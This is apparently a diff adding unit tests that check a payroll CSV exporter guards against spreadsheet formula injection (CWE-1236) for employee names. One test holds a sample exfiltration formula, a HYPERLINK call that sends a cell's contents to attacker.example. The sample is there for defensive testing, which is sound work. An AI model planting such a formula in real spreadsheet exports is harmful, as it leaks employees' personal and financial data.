@@ -95,3 +95,54 @@ describe('toBankWpsAoa', () => {
     expect(aoa[headerIdx + 1][0]).toBe('1234567890');
   });
 });
+
+describe('toMudadCsv — spreadsheet formula injection (CWE-1236)', () => {
+  // The WPS/Mudad file carries names, national IDs, IBANs and net salaries, and
+  // finance staff open it in Excel before uploading it to the bank/government
+  // portal. Employee names are user-supplied (typed, or imported from the Arabic
+  // employee Excel template), so a name that starts with a formula trigger must
+  // not be evaluated on the reviewer's machine.
+  it.each(['=1+1', '+1', '-1', '@SUM(A1)', '\tinjected', '\rinjected'])(
+    'prefixes %j so a spreadsheet does not evaluate it',
+    (name) => {
+      const csv = toMudadCsv(mudadRows(buildWpsExport([baseEmp({ name })])), '2026-07');
+      // Read the name column back out of the data row rather than pattern-matching
+      // the whole document: the value itself may contain regex metacharacters.
+      const nameIndex = WPS_COLUMNS.findIndex((c) => c.key === 'name');
+      const dataRow = csv.split('\r\n')[1];
+      const raw = dataRow.split(',')[nameIndex];
+      // A value containing \r or \n also gets structurally quoted, so strip the
+      // surrounding quotes before asserting on the neutralisation itself.
+      const field = raw.startsWith('"') ? raw.slice(1, -1).replaceAll('""', '"') : raw;
+      expect(field).toBe(`'${name}`);
+    },
+  );
+
+  it('neutralises a data-exfiltration formula while keeping CSV structure intact', () => {
+    const name = '=HYPERLINK("http://attacker.example/?d="&C2,"open")';
+    const csv = toMudadCsv(mudadRows(buildWpsExport([baseEmp({ name })])), '2026-07');
+    expect(csv).not.toMatch(/(^|,)=HYPERLINK/m);
+    // Contains a comma and quotes, so it must also be quoted and quote-doubled.
+    expect(csv).toContain(`"'=HYPERLINK(""http://attacker.example/?d=""&C2,""open"")"`);
+    // Header + exactly one data row — no injected rows.
+    expect(csv.split('\r\n')).toHaveLength(2);
+  });
+
+  it('leaves ordinary names and numeric columns untouched', () => {
+    const csv = toMudadCsv(mudadRows(buildWpsExport([baseEmp()])), '2026-07');
+    expect(csv).toContain('أحمد السيد');
+    expect(csv).not.toContain("'أحمد");
+    // A negative number would trip the '-' trigger, so money must stay numeric.
+    expect(csv).not.toMatch(/'\d/);
+  });
+
+  it('still escapes commas, quotes and newlines (structural escaping preserved)', () => {
+    const csv = toMudadCsv(
+      mudadRows(buildWpsExport([baseEmp({ name: 'Ali, "Abu" Khalid\nSecond' })])),
+      '2026-07',
+    );
+    expect(csv).toContain('"Ali, ""Abu"" Khalid\nSecond"');
+    // The embedded newline is inside a quoted field, so it must not create a row.
+    expect(csv.split('\r\n')).toHaveLength(2);
+  });
+});
